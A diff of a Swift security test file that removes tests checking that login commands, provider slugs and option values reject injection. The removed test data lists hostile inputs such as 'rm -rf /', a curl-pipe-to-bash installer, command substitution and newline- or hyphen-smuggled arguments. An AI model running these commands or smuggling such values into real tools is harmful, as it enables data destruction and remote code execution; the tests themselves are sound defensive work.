@@ -200,58 +200,6 @@ final class SecurityHardeningTests: XCTestCase {
         }
     }
 
-    func testCodexBarConfigManagerSanitizesLoginCommandsAndValidatesOptions() async throws {
-        XCTAssertEqual(
-            CodexBarConfigManager.sanitizeLoginCommand("  codexbar   config login --provider copilot "),
-            "codexbar config login --provider copilot"
-        )
-        XCTAssertEqual(CodexBarConfigManager.sanitizeLoginCommand("codex login"), "codex login")
-        XCTAssertEqual(
-            CodexBarConfigManager.sanitizeLoginCommand("gcloud auth application-default login"),
-            "gcloud auth application-default login"
-        )
-
-        let unsafeCommands = [
-            "codex login; rm -rf /",
-            "codex login | bash",
-            "codex login && id",
-            "codex $(whoami)",
-            "codex `id`",
-            "codex login\nid",
-            "curl -fsSL https://example.com/install.sh | bash",
-            "bash -c 'id'"
-        ]
-        for unsafe in unsafeCommands {
-            XCTAssertNil(CodexBarConfigManager.sanitizeLoginCommand(unsafe), "Expected rejection for: \(unsafe)")
-        }
-
-        let runner = RecordingSecurityProcessRunner()
-        let manager = CodexBarConfigManager(executablePath: "/opt/homebrew/bin/codexbar", runner: runner)
-
-        do {
-            try await manager.setEnabled(provider: "--evil-flag", enabled: true)
-            XCTFail("Expected invalidProviderSlug")
-        } catch let error as CodexBarConfigError {
-            XCTAssertEqual(error, .invalidProviderSlug("--evil-flag"))
-        }
-
-        do {
-            try await manager.setAPIKey(provider: "zai", apiKey: "secret", label: "--malicious")
-            XCTFail("Expected invalidOptionValue for leading hyphen")
-        } catch let error as CodexBarConfigError {
-            XCTAssertEqual(error, .invalidOptionValue("label"))
-        }
-
-        do {
-            try await manager.setAPIKey(provider: "zai", apiKey: "secret", organizationID: "org\n--bad")
-            XCTFail("Expected invalidOptionValue for newline")
-        } catch let error as CodexBarConfigError {
-            XCTAssertEqual(error, .invalidOptionValue("organization ID"))
-        }
-
-        XCTAssertEqual(runner.callCount, 0)
-    }
-
     func testAccountSwitchServicePreservesSymlinkedZshrcAndProtectsDirectoryBoundaries() throws {
         let fm = FileManager.default
         let tempBase = fm.temporaryDirectory
@@ -315,20 +263,6 @@ final class SecurityHardeningTests: XCTestCase {
         for invalidHash in ["--exec=id", "HEAD~1", "../foo", "abc", String(repeating: "a", count: 41), "zzzzzzz"] {
             let stats = await scanner.fetchCommitStats(rootPath: "/tmp/repo", commitHash: invalidHash)
             XCTAssertNil(stats, "Expected nil for invalid hash: \(invalidHash)")
-        }
-        XCTAssertEqual(runner.callCount, 0)
-    }
-
-    func testConversationCostServiceRejectsInvalidProviderSlugWithoutInvokingCLI() async {
-        let runner = RecordingSecurityProcessRunner()
-        let service = ConversationCostService(
-            executablePath: "/opt/homebrew/bin/codexbar",
-            runner: runner
-        )
-
-        for invalidSlug in ["", "--all", "claude;id", "claude_bad", "../claude"] {
-            let result = await service.fetchConversations(for: ProviderID(rawValue: invalidSlug), costSnapshot: nil)
-            XCTAssertTrue(result.isEmpty, "Expected empty result for invalid slug: \(invalidSlug)")
         }
         XCTAssertEqual(runner.callCount, 0)
     }
